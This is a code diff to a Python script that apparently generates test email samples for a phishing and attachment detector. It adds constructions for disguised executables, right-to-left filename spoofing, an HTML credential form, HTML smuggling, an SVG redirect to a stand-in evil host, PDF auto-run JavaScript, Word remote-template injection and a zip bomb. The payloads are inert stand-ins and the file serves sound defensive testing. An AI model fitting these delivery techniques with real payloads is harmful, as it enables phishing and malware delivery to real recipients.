@@ -12,12 +12,15 @@ tests/test_corpus.py fails if the committed samples drift from this script.
 from __future__ import annotations
 
 import base64
+import io
 import ipaddress
+import zipfile
 from dataclasses import dataclass
 from pathlib import Path
 from urllib.parse import quote
 
 SAMPLES_DIR = Path(__file__).parent / "samples"
+FIXTURES_DIR = Path(__file__).parent.parent / "fixtures"
 
 RCPT = "reader@recipient.example"
 MX = "mx.recipient.example"
@@ -31,6 +34,9 @@ class Sample:
     expect: frozenset[str]
     forbid: frozenset[str] = frozenset()
     org_domains: tuple[str, ...] = ()  # passed as --org-domain when analysing
+    # False when the bytes depend on the local zlib (compressed images, deflated ZIPs):
+    # zlib and zlib-ng compress differently, so only the analysis result is compared.
+    deterministic: bool = True
 
 
 def _eml(headers: list[str], body: str) -> bytes:
@@ -312,7 +318,7 @@ def minimal_headers() -> Sample:
 
 def hostile_subject() -> Sample:
     """The subject decodes to a terminal escape sequence and a right-to-left override."""
-    evil = "Invoice \x1b[2J\x1b[31mPAID‮txt.exe"
+    evil = "Invoice \x1b[2J\x1b[31mPAID\u202etxt.exe"
     encoded = base64.b64encode(evil.encode("utf-8")).decode("ascii")
     when = "Sun, 07 Jun 2026 10:00:00 +0000"
     hops = _final_hops("mail.northwind-books.example", "198.51.100.20", "Hs01", when)
@@ -625,6 +631,390 @@ def own_org_lookalike() -> Sample:
     )
 
 
+# --- Attachments (milestone M3) -------------------------------------------------------
+
+# Harmless stand-ins: correct magic bytes, no working code.
+FAKE_PE = b"MZ" + b"\x00" * 62 + b"Albireo test stand-in. This is not a program.\n"
+FAKE_LNK = b"L\x00\x00\x00\x01\x14\x02\x00" + b"\x00" * 68 + b"Albireo test stand-in.\n"
+FIXED_ZIP_TIME = (2026, 6, 1, 0, 0, 0)
+
+
+@dataclass(frozen=True)
+class Attachment:
+    filename: str
+    content_type: str
+    data: bytes
+    inline: bool = False
+    content_id: str | None = None
+
+
+def _filename_params(filename: str) -> str:
+    if filename.isascii():
+        return f'filename="{filename}"'
+    return "filename*=utf-8''" + quote(filename, safe="")
+
+
+def _with_attachments(headers: list[str], text: str, attachments: list[Attachment]) -> bytes:
+    parts = [f'--mix-boundary\nContent-Type: text/plain; charset="utf-8"\n\n{text.strip()}\n']
+    for att in attachments:
+        disposition = "inline" if att.inline else "attachment"
+        encoded = base64.encodebytes(att.data).decode("ascii").strip()
+        lines = [
+            "--mix-boundary",
+            f"Content-Type: {att.content_type}",
+            "Content-Transfer-Encoding: base64",
+            f"Content-Disposition: {disposition}; {_filename_params(att.filename)}",
+        ]
+        if att.content_id:
+            lines.append(f"Content-ID: <{att.content_id}>")
+        parts.append("\n".join(lines) + "\n\n" + encoded + "\n")
+    body = "\n".join(parts) + "--mix-boundary--\n"
+    return _eml(
+        [*headers, "MIME-Version: 1.0", 'Content-Type: multipart/mixed; boundary="mix-boundary"'],
+        body,
+    )
+
+
+def _zip(files: list[tuple[str, bytes]], compress: bool = False) -> bytes:
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as zf:
+        for name, data in files:
+            info = zipfile.ZipInfo(name, date_time=FIXED_ZIP_TIME)
+            info.compress_type = zipfile.ZIP_DEFLATED if compress else zipfile.ZIP_STORED
+            zf.writestr(info, data)
+    return buf.getvalue()
+
+
+def _mark_zip_encrypted(data: bytes) -> bytes:
+    """Set the 'encrypted' flag on every entry (real encryption is not needed to test it)."""
+    out = bytearray(data)
+    for signature, flag_offset in ((b"PK\x03\x04", 6), (b"PK\x01\x02", 8)):
+        start = 0
+        while (pos := out.find(signature, start)) != -1:
+            out[pos + flag_offset] |= 0x01
+            start = pos + 4
+    return bytes(out)
+
+
+def _qr_png(text: str) -> bytes:
+    import zxingcpp
+    from PIL import Image
+
+    barcode = zxingcpp.create_barcode(text, zxingcpp.BarcodeFormat.QRCode)
+    matrix = memoryview(zxingcpp.write_barcode_to_image(barcode, scale=8))
+    height, width = matrix.shape
+    buf = io.BytesIO()
+    Image.frombytes("L", (width, height), matrix.tobytes()).save(buf, "PNG")
+    return buf.getvalue()
+
+
+def _pdf(objects: list[str]) -> bytes:
+    """A minimal valid PDF with a correct cross-reference table."""
+    out = b"%PDF-1.7\n"
+    offsets = []
+    for number, body in enumerate(objects, 1):
+        offsets.append(len(out))
+        out += f"{number} 0 obj\n{body}\nendobj\n".encode("latin-1")
+    xref = len(out)
+    out += f"xref\n0 {len(objects) + 1}\n0000000000 65535 f \n".encode()
+    for offset in offsets:
+        out += f"{offset:010d} 00000 n \n".encode()
+    out += (
+        f"trailer\n<< /Size {len(objects) + 1} /Root 1 0 R >>\nstartxref\n{xref}\n%%EOF\n"
+    ).encode()
+    return out
+
+
+def _mail_headers(sender: str, subject: str, smtp_id: str, day: int) -> list[str]:
+    domain = sender.rpartition("@")[2].rstrip(">")
+    when = f"Mon, {day:02d} Jun 2026 10:00:05 +0000"
+    return [
+        *_delivered(
+            f"mail.{domain}",
+            "203.0.113.90",
+            smtp_id,
+            when,
+            f"spf=pass smtp.mailfrom={domain}; dkim=none; dmarc=none header.from={domain}",
+        ),
+        f"From: {sender}",
+        f"To: {RCPT}",
+        f"Subject: {subject}",
+        f"Date: Mon, {day:02d} Jun 2026 10:00:01 +0000",
+        f"Message-ID: <{smtp_id}@{domain}>",
+    ]
+
+
+def attachment_executables() -> Sample:
+    return Sample(
+        "attachment_executables",
+        "A program disguised as a PDF (invoice.pdf.exe) and one whose name is reversed by a "
+        "right-to-left override character.",
+        _with_attachments(
+            _mail_headers("Billing <billing@cheap-mailer.example>", "Invoice", "Ax01", 15),
+            "Please see the attached invoice.",
+            [
+                Attachment("Invoice_2026.pdf.exe", "application/octet-stream", FAKE_PE),
+                Attachment("photo\u202egnp.scr", "application/octet-stream", FAKE_PE),
+            ],
+        ),
+        expect=frozenset(
+            {"attachment.executable", "attachment.double_extension", "attachment.bidi_filename"}
+        ),
+    )
+
+
+def attachment_disguised() -> Sample:
+    page = (
+        "<html><body><h1>Secure document</h1>"
+        '<form action="https://collect.cheap-mailer.example/p" method="post">'
+        '<input name="email"><input type="password" name="pw"></form></body></html>'
+    )
+    return Sample(
+        "attachment_disguised",
+        "statement.pdf is really an HTML phishing page with a password form.",
+        _with_attachments(
+            _mail_headers("Bank <alerts@cheap-mailer.example>", "Statement", "Ad01", 15),
+            "Your statement is attached.",
+            [Attachment("statement.pdf", "application/pdf", page.encode())],
+        ),
+        expect=frozenset(
+            {"attachment.type_mismatch", "attachment.html", "attachment.html_credential_form"}
+        ),
+    )
+
+
+def html_smuggling() -> Sample:
+    payload = base64.b64encode(b"Albireo test stand-in, not a disk image. " * 80).decode()
+    page = f"""<html><body><p>Loading your document...</p><script>
+var data = atob("{payload}");
+var bytes = new Uint8Array(data.length);
+for (var i = 0; i < data.length; i++) {{ bytes[i] = data.charCodeAt(i); }}
+var blob = new Blob([bytes], {{type: "application/octet-stream"}});
+var a = document.createElement("a");
+a.href = URL.createObjectURL(blob);
+a.download = "Invoice.iso";
+a.click();
+</script></body></html>"""
+    svg = (
+        '<svg xmlns="http://www.w3.org/2000/svg" onload="location.href=\'https://evil.example/\'">'
+        "<script>void 0;</script></svg>"
+    )
+    return Sample(
+        "html_smuggling",
+        "An HTML attachment builds a file in the browser and saves it; an SVG with script.",
+        _with_attachments(
+            _mail_headers("Docs <docs@cheap-mailer.example>", "Shared file", "Hs02", 16),
+            "Open the attachment to view the document.",
+            [
+                Attachment("Document.html", "text/html", page.encode()),
+                Attachment("logo.svg", "image/svg+xml", svg.encode()),
+            ],
+        ),
+        expect=frozenset(
+            {
+                "attachment.html_smuggling",
+                "attachment.html_obfuscated_script",
+                "attachment.svg_active",
+                "attachment.html",
+            }
+        ),
+    )
+
+
+def archives() -> Sample:
+    inner = _zip([("tools/run.js", b"// Albireo test stand-in\n")])
+    outer = _zip([("Invoice.pdf.lnk", FAKE_LNK), ("more.zip", inner)])
+    locked = _mark_zip_encrypted(_zip([("Payment.docm", b"Albireo test stand-in\n")]))
+    bomb = _zip([("zeros.bin", b"\x00" * (3 * 1024 * 1024))], compress=True)
+    return Sample(
+        "archives",
+        "A ZIP hiding a shortcut and a nested ZIP with a script, a password-protected ZIP, "
+        "and a small zip bomb (3 MB of zeros, ratio over 100:1).",
+        _with_attachments(
+            _mail_headers("Courier <track@cheap-mailer.example>", "Delivery", "Ar01", 17),
+            "Password for the archive: 1234",
+            [
+                Attachment("Delivery.zip", "application/zip", outer),
+                Attachment("Payment.zip", "application/zip", locked),
+                Attachment("logs.zip", "application/zip", bomb),
+            ],
+        ),
+        expect=frozenset(
+            {
+                "attachment.shortcut",
+                "attachment.double_extension",
+                "attachment.script",
+                "attachment.archive_encrypted",
+                "attachment.archive_bomb",
+            }
+        ),
+        deterministic=False,
+    )
+
+
+def quishing() -> Sample:
+    png = _qr_png("https://paypa1-login.example/m?id=7")
+    from PIL import Image
+
+    pdf_buf = io.BytesIO()
+    Image.open(io.BytesIO(_qr_png("https://evil-docs.example/scan"))).save(pdf_buf, "PDF")
+    headers = _mail_headers("Security <security@cheap-mailer.example>", "MFA reset", "Qr01", 18)
+    return Sample(
+        "quishing",
+        "QR codes in an inline image and inside a PDF point to phishing sites.",
+        _with_attachments(
+            headers,
+            "Scan the code with your phone to verify your account within 24 hours.",
+            [
+                Attachment("qr.png", "image/png", png, inline=True, content_id="qr@x"),
+                Attachment("MFA-instructions.pdf", "application/pdf", pdf_buf.getvalue()),
+            ],
+        ),
+        expect=frozenset(
+            {
+                "attachment.qr_code",
+                "domain.brand_in_name",
+                "language.credentials",
+                "language.urgency",
+            }
+        ),
+        deterministic=False,
+    )
+
+
+def pdf_tricks() -> Sample:
+    pdf = _pdf(
+        [
+            "<< /Type /Catalog /Pages 2 0 R /OpenAction 4 0 R >>",
+            "<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+            "<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] /Annots [5 0 R] >>",
+            '<< /Type /Action /S /J#61vaScript /JS (app.alert\\("Albireo test"\\);) >>',
+            "<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] "
+            "/A << /S /URI /URI (http://203.0.113.80/login) >> >>",
+        ]
+    )
+    return Sample(
+        "pdf_tricks",
+        "A PDF that runs JavaScript on open (keyword hidden as /J#61vaScript) and links to "
+        "a raw IP address.",
+        _with_attachments(
+            _mail_headers("Fax <fax@cheap-mailer.example>", "New fax", "Pd01", 19),
+            "You have received a fax.",
+            [Attachment("fax.pdf", "application/pdf", pdf)],
+        ),
+        expect=frozenset(
+            {
+                "attachment.pdf.javascript",
+                "attachment.pdf.auto_action",
+                "attachment.pdf.obfuscated_names",
+                "url.ip_host",
+            }
+        ),
+    )
+
+
+def office_macros() -> Sample:
+    fixtures = FIXTURES_DIR / "oletools"
+    office = [
+        ("sample_with_vba.ppt", "application/vnd.ms-powerpoint"),
+        ("oleform-PR314.docm", "application/vnd.ms-word.document.macroEnabled.12"),
+        ("excel4_sample_macro.xlsm", "application/vnd.ms-excel.sheet.macroEnabled.12"),
+        ("encrypted.docx", "application/vnd.openxmlformats-officedocument"),
+    ]
+    return Sample(
+        "office_macros",
+        "Benign Office files from the oletools test suite: VBA macros, an Excel 4 macro "
+        "sheet and an encrypted document.",
+        _with_attachments(
+            _mail_headers("HR <hr@cheap-mailer.example>", "Documents", "Om01", 20),
+            "Enable editing and content to view the documents.",
+            [Attachment(n, t, (fixtures / n).read_bytes()) for n, t in office],
+        ),
+        expect=frozenset(
+            {
+                "attachment.office.macros",
+                "attachment.office.xlm_macros",
+                "attachment.office.encrypted",
+                "attachment.office.event_macros",
+            }
+        ),
+        forbid=frozenset({"attachment.office.autoexec"}),  # Action_Click is not run on open
+    )
+
+
+def remote_template() -> Sample:
+    content_types = (
+        '<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/'
+        'package/2006/content-types"><Default Extension="xml" ContentType="application/xml"/>'
+        "</Types>"
+    )
+    settings_rels = (
+        '<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.'
+        'openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://'
+        'schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" '
+        'Target="http://203.0.113.5/templates/t.dotm" TargetMode="External"/></Relationships>'
+    )
+    docx = _zip(
+        [
+            ("[Content_Types].xml", content_types.encode()),
+            ("word/document.xml", b"<w:document/>"),
+            ("word/_rels/settings.xml.rels", settings_rels.encode()),
+        ]
+    )
+    clean = (FIXTURES_DIR / "oletools" / "harmless-clean.docx").read_bytes()
+    return Sample(
+        "remote_template",
+        "A Word document that loads a template from a remote server when opened (template "
+        "injection), next to a clean document.",
+        _with_attachments(
+            _mail_headers("Legal <legal@cheap-mailer.example>", "Contract", "Rt01", 21),
+            "Please review the contract.",
+            [
+                Attachment("Contract.docx", "application/octet-stream", docx),
+                Attachment("Terms.docx", "application/octet-stream", clean),
+            ],
+        ),
+        expect=frozenset({"attachment.office.remote_template", "url.ip_host"}),
+        forbid=frozenset({"attachment.office.macros", "attachment.type_mismatch"}),
+    )
+
+
+def clean_attachment() -> Sample:
+    from PIL import Image
+
+    buf = io.BytesIO()
+    Image.new("RGB", (120, 40), (30, 90, 160)).save(buf, "PNG")
+    return Sample(
+        "clean_attachment",
+        "An ordinary document and a logo image: nothing risky.",
+        _with_attachments(
+            _mail_headers("Northwind <news@northwind-books.example>", "Catalogue", "Ca01", 22),
+            "Our new catalogue is attached.",
+            [
+                Attachment(
+                    "Catalogue.docx",
+                    "application/vnd.openxmlformats-officedocument.wordprocessingml.document",
+                    (FIXTURES_DIR / "oletools" / "harmless-clean.docx").read_bytes(),
+                ),
+                Attachment("logo.png", "image/png", buf.getvalue(), inline=True, content_id="l@x"),
+            ],
+        ),
+        expect=frozenset(),
+        forbid=frozenset(
+            {
+                "attachment.office.macros",
+                "attachment.qr_code",
+                "attachment.type_mismatch",
+                "attachment.executable",
+                "attachment.double_extension",
+                "attachment.parse_error",
+                "attachment.html",
+            }
+        ),
+        deterministic=False,
+    )
+
+
 def all_samples() -> list[Sample]:
     return [
         legit_newsletter(),
@@ -641,13 +1031,25 @@ def all_samples() -> list[Sample]:
         rewritten_links(),
         html_tricks(),
         own_org_lookalike(),
+        attachment_executables(),
+        attachment_disguised(),
+        html_smuggling(),
+        archives(),
+        quishing(),
+        pdf_tricks(),
+        office_macros(),
+        remote_template(),
+        clean_attachment(),
     ]
 
 
-def write_samples(directory: Path = SAMPLES_DIR) -> list[Path]:
+def write_samples(directory: Path = SAMPLES_DIR, only_new: bool = False) -> list[Path]:
+    """Write every sample. With only_new, keep existing non-deterministic samples as they are."""
     directory.mkdir(parents=True, exist_ok=True)
     written = []
     for sample in all_samples():
+        if only_new and not sample.deterministic and (directory / f"{sample.name}.eml").exists():
+            continue
         path = directory / f"{sample.name}.eml"
         path.write_bytes(sample.raw)
         written.append(path)
